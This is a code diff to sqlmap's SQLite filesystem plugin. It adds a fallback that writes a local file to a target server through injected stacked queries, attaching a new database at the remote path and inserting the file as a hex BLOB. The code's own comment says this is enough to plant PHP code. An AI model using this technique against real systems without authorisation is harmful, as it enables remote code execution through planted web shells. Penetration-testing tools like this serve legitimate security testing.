@@ -5,7 +5,10 @@ Copyright (c) 2006-2026 sqlmap developers (https://sqlmap.org)
 See the file 'LICENSE' for copying permission
 """
 
+from lib.core.common import randomStr
 from lib.core.common import singleTimeWarnMessage
+from lib.core.convert import encodeHex
+from lib.core.data import conf
 from lib.core.data import kb
 from lib.core.data import logger
 from lib.core.decorators import cachedmethod
@@ -86,4 +89,42 @@ class Filesystem(GenericFilesystem):
         return self.askCheckWrittenFile(localFile, remoteFile, forceCheck)
 
     def stackedWriteFile(self, localFile, remoteFile, fileType, forceCheck=False):
-        return self.nonStackedWriteFile(localFile, remoteFile, fileType, forceCheck)
+        if self._checkFunction("writefile"):
+            return self.nonStackedWriteFile(localFile, remoteFile, fileType, forceCheck)
+
+        with open(localFile, "rb") as f:
+            content = f.read()
+
+        # NOTE: content has to fit into one page as otherwise SQLite splits it
+        pageSize = 4096
+        while pageSize < len(content) + 256:
+            pageSize *= 2
+
+        if pageSize > 65536:
+            errMsg = "on SQLite it is not possible to write files larger than 65280 bytes "
+            errMsg += "without the 'fileio' extension function 'writefile'"
+            raise SqlmapUnsupportedFeatureException(errMsg)
+
+        warnMsg = "function 'writefile' is not available. Going to write a new SQLite "
+        warnMsg += "database file having the content of the local file inside, which is "
+        warnMsg += "enough for (e.g.) PHP code as everything around it is ignored"
+        logger.warning(warnMsg)
+
+        db, table = randomStr(lowercase=True), randomStr(lowercase=True)
+
+        statements = (
+            "ATTACH DATABASE '%s' AS %s" % (remoteFile, db),
+            "PRAGMA %s.page_size=%d" % (db, pageSize),
+            "CREATE TABLE %s.%s(%s BLOB)" % (db, table, self.tblField),
+            "INSERT INTO %s.%s VALUES(X'%s')" % (db, table, encodeHex(content, binary=False)),
+            "DETACH DATABASE %s" % db
+        )
+
+        # NOTE: everything has to be in one request, as ATTACH lasts only as long as the connection
+        for query in (statements if conf.direct else (';'.join(statements),)):
+            inject.goStacked(query)
+
+        infoMsg = "the file '%s' should be written now, although that cannot be confirmed" % remoteFile
+        logger.info(infoMsg)
+
+        return True
